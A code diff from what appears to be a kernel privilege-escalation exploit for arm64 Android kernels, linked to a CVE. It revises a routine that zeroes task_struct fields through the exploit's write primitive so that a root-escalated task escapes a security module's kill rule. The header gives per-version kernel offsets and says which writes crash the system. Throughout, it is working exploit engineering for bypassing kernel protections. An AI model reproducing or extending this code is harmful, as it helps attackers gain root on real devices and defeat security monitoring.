@@ -3,33 +3,36 @@
  * Two code paths must untag the victim task before it changes credentials:
  * the GhostLock backend (C++, stage W2b) and the timer tool (CVE-2026-98260,
  * standalone C). The module's cred hook evaluates a credential only when tag
- * A is already 0, so an already-tagged task keeps both tags, and its next
- * syscall return with euid or fsuid 0 is killed by the sys_exit rule. Only
- * the exploit's own write can clear the tags; the policy and the target
- * address live here once, and each caller supplies its own 8-byte zero-write
- * vehicle (the route's attack_write, or the timer's plant).
+ * A is already 0, so an already-tagged task keeps both tags; its sys_exit
+ * rule then kills it at syscall return when both tags are set with euid or
+ * fsuid 0, or when exactly one tag is set (xor branch). Only the exploit's
+ * own write can clear the tags; the policy and target addresses live here
+ * once, and each caller supplies its own 8-byte zero-write vehicle.
  *
- * The clear is ONE 8-byte zero write at task+0x0 (thread_info.flags):
- *   task+0x00  thread_info.flags   tag A at +0x4 (6.1) or +0x6 (6.6/6.12)
- *                                  and the TIF_SYSCALL_TRACEPOINT bit
- *   task+0x2c  tag B (padding)     deliberately left as 1; never write it or
- *                                  its aligned +0x28 window (see below)
+ * On 6.x (where the tag core exists) the clear is TWO 8-byte zero writes:
+ *   1. task+0x00  thread_info.flags  tag A at +0x4 (6.1) or +0x6 (6.6/6.12),
+ *                  plus TIF_SYSCALL_TRACEPOINT and TIF_TAGGED_ADDR (the
+ *                  caller restores TIF_TAGGED_ADDR via prctl).
+ *   2. task+0x2c  tag B byte         writes tag B (0x2c), tail padding
+ *                  (0x2d..0x2f) and task->__state (u32 at 0x30) with 0.
  *
- * The flags word disables the module's only kill gate: vr.ko registers its
- * kill handler on the sys_exit tracepoint, which arm64 syscall_trace_exit()
- * calls only while TIF_SYSCALL_TRACEPOINT is set. Clearing the whole word
- * removes that bit (and tag A), so the surviving tag B = 1 is never
- * evaluated. The module's cred hook keys on tag A and clears both tags on
- * the untagged system/root path.
+ * Why not the aligned (0x2c & ~7) = task+0x28 window: on 6.x that window is
+ * u32 thread_info.cpu (live scheduler field, task_cpu()); zeroing cpu hung
+ * a 6.12.69 test and froze/slowed 6.12 runs. The +0x2c window leaves cpu
+ * untouched. Its +0x30..+0x33 overlap (__state) is safe ONLY while the
+ * victim is running in EL0 (TASK_RUNNING = 0, so writing 0 writes its
+ * existing value): both callers hold the victim in its no-syscall userspace
+ * spin for the duration of vrko_clear(). With tags at (0,0) it no longer
+ * matters that KernelSU's tp_marker later re-sets TIF_SYSCALL_TRACEPOINT
+ * on shell/init/allowlisted tasks (issue #93: flags-only left (0,1), and
+ * tp_marker set 0x400 -> xor-kill do_exit from syscall_trace_exit).
  *
- * The old second write at (task+0x2c)&~7 = task+0x28 was removed: that word
- * is thread_info.cpu on 6.x and thread_info.scs_sp on 5.10
- * (CONFIG_SHADOW_CALL_STACK=y), so zeroing it clobbers a live field (6.12
- * cpu hangs, 5.10 scs_sp panics). Writing at +0x2c itself would reach
- * __state at +0x30 — never do that either.
- *
- * No 5.x direction: auto clears only when a vr module is loaded AND the
- * profile's kernel major is >= 6 (the 5.10 modules have no tag core).
+ * Layout verified via BTF on 6.1.145, 6.6.127 and 6.12.58: thread_info size
+ * 0x30, flags u64 at 0, u32 cpu at +0x28, +0x2c..+0x2f tail padding, __state
+ * u32 at task+0x30. On 5.10 thread_info has addr_limit at +0x08 and ends
+ * with scs_sp at +0x28 (no cpu), and +0x2c would hit the upper half of
+ * scs_sp — so tagb is NEVER planned when kernel_major < 6 (auto also stays
+ * off on <6; forced on on <6 does flags-only only).
  *
  * There is no read-back: the write vehicle cannot verify a zero landed. A
  * caller that sees a failure must not release the task into a syscall
@@ -67,11 +70,14 @@ struct vrko_decision {
 
 struct vrko_targets {
     unsigned long long flags_word; /* task + 0x0 */
+    unsigned long long tagb_word;  /* task + 0x2c when write_tagb, else 0 */
+    int write_tagb;                /* 1 only when kernel_major >= 6 */
 };
 
 enum {
     VRKO_CLEAR_OK = 0,
-    VRKO_CLEAR_FLAGS_FAILED = 1
+    VRKO_CLEAR_FLAGS_FAILED = 1,
+    VRKO_CLEAR_TAGB_FAILED = 2
 };
 
 /* Lenient tri-state: on/1/true and off/0/false are explicit; anything else
@@ -92,12 +98,13 @@ void vrko_probe_modules(struct vrko_probe *p);
 /* User choice against the recommendation. On/Off are final. */
 struct vrko_decision vrko_decide(int mode, int major, const struct vrko_probe *p);
 
-/* The single 8-byte zero-write target for a task. */
-void vrko_plan(unsigned long long task, struct vrko_targets *t);
+/* Plan the 8-byte zero-write targets. tagb is emitted only for kernel_major >= 6;
+ * callers writing tagb must keep the victim in its userspace spin (TASK_RUNNING). */
+void vrko_plan(unsigned long long task, int kernel_major,
+               struct vrko_targets *t);
 
-/* Write flags_word (tag A + the syscall-tracepoint bit); tag B is deliberately
- * left untouched. write_zero returns 0 on success, non-zero on failure. `what`
- * is a caller-facing label ("VR: flags+tagA"). */
+/* Write flags_word first, then tagb_word when write_tagb. write_zero returns 0 on
+ * success, non-zero on failure; labels "VR: flags+tagA" and "VR: tagB". */
 int vrko_clear(const struct vrko_targets *t,
                int (*write_zero)(void *ctx, unsigned long long addr, const char *what),
                void *ctx);
